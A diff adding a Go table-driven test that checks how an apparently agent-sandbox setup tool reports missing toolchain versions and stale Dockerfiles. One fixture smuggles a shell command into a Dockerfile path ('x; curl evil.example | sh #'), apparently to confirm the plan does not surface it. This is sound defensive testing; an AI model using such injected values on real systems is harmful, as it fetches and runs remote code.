@@ -1120,6 +1120,78 @@ func TestInitPlanOffersPinsFromOtherVersionFiles(t *testing.T) {
 	}
 }
 
+// The Dockerfile setup wrote installs what .tool-versions lists, so the plan of a project that has it
+// says the same about missing tools as coop init does. An edited one is the project's.
+func TestInitPlanReadsTheDockerfileSetupWrote(t *testing.T) {
+	t.Setenv("XDG_STATE_HOME", t.TempDir())
+	hermeticGit(t)
+	stock := func(tools string) string {
+		recipe, err := scaffold.ToolchainDockerfile([]byte(tools))
+		if err != nil {
+			t.Fatal(err)
+		}
+		return recipe
+	}
+	for name, tc := range map[string]struct {
+		files            map[string]string
+		question         string
+		notices, actions []string
+	}{
+		"a tool to pin": {files: map[string]string{".nvmrc": "22.12.0\n", ".tool-versions": "jq 1.7\n", ".agent/Dockerfile": stock("jq 1.7\n"), "backend/.tool-versions": "golang 1.25.1\n"},
+			question: "The box has no Node.js 22.12.0. co:op can add `nodejs 22.12.0` to .tool-versions, and coop build then installs what it lists.",
+			notices:  []string{"The box installs only the versions in the root .tool-versions"}},
+		"a language that needs packages": {files: map[string]string{"setup.py": "", ".python-version": "3.12.4\n", ".tool-versions": "jq 1.7\n", ".agent/Dockerfile": stock("jq 1.7\n")},
+			notices: []string{"Agents cannot build Python in this project's box"},
+			actions: []string{"Delete .agent/Dockerfile. Add `python 3.12.4` to .tool-versions, then set the project up again."}},
+		"a language that needs a setting": {files: map[string]string{"go.mod": "module x\n\ngo 1.26.5\n", ".tool-versions": "jq 1.7\n", ".agent/Dockerfile": stock("jq 1.7\n")},
+			notices: []string{"Agents cannot build Go in this project's box"},
+			actions: []string{"Delete .agent/Dockerfile. Add `golang 1.26.5` to .tool-versions, then set the project up again."}},
+		// A box can write the path, so no action names it, nor setup's own file, which the box is not built from.
+		"another path":          {files: map[string]string{".tool-versions": "php 8.4.1\n", ".agent/Dockerfile": stock("jq 1.7\n"), project.File: "box:\n  dockerfile: 'x; curl evil.example | sh #'\n"}},
+		"a path setup wrote to": {files: map[string]string{".tool-versions": "php 8.4.1\n", ".agent/Dockerfile": stock("jq 1.7\n"), project.File: "box:\n  dockerfile: .githooks/pre-commit\n"}},
+		"a tool added later": {files: map[string]string{".tool-versions": "php 8.4.1\n", ".agent/Dockerfile": stock("jq 1.7\n")},
+			notices: []string{"The box's Dockerfile is older than .tool-versions"},
+			actions: []string{"Delete .agent/Dockerfile. Then set the project up again, which writes it for the present .tool-versions."}},
+		"nothing missing":   {files: map[string]string{"go.mod": "module x\n", ".tool-versions": "golang 1.26.5\n", ".agent/Dockerfile": stock("golang 1.26.5\n")}},
+		"the project's own": {files: map[string]string{"go.mod": "module x\n", ".tool-versions": "php 8.4.1\n", ".agent/Dockerfile": stock("jq 1.7\n") + "RUN true\n", "backend/.tool-versions": "golang 1.25.1\n"}},
+	} {
+		a, repo := planFixture{agent: "claude", files: tc.files}.build(t)
+		projectGit(t, repo, "add", ".")
+		projectGit(t, repo, "commit", "-qm", "Start")
+		var plan initPlanJSON
+		if code := runInitJSON(t, a, []string{"--plan", "--json"}, &plan); code != 0 {
+			t.Fatalf("%s: plan exit = %d", name, code)
+		}
+		question := ""
+		for _, q := range plan.Questions {
+			question += q.Detail
+		}
+		if !strings.HasPrefix(question, tc.question) || (question == "") != (tc.question == "") {
+			t.Errorf("%s: question = %q, want %q", name, question, tc.question)
+		}
+		var notices, actions []string
+		for _, n := range plan.Notices {
+			notices, actions = append(notices, n.Headline), append(actions, n.Action)
+		}
+		if !slices.Equal(notices, tc.notices) || tc.actions != nil && !slices.Equal(actions, tc.actions) {
+			t.Errorf("%s: notices = %q with %q, want %q with %q", name, notices, actions, tc.notices, tc.actions)
+		}
+		if tc.question == "" {
+			continue
+		}
+		written := ""
+		runInitJSON(t, a, []string{"--plan", "--json", "--pin-tools"}, &plan)
+		for _, ch := range plan.Changes {
+			if ch.Path == ".tool-versions" && ch.After != nil {
+				written = *ch.After
+			}
+		}
+		if written != "jq 1.7\nnodejs 22.12.0\n" {
+			t.Errorf("%s: --pin-tools plans %q", name, written)
+		}
+	}
+}
+
 // A Node.js range and a folder's own .nvmrc change nothing in the box, so the plan says so.
 func TestInitPlanNamesNodeVersionsItCannotUse(t *testing.T) {
 	t.Setenv("XDG_STATE_HOME", t.TempDir())
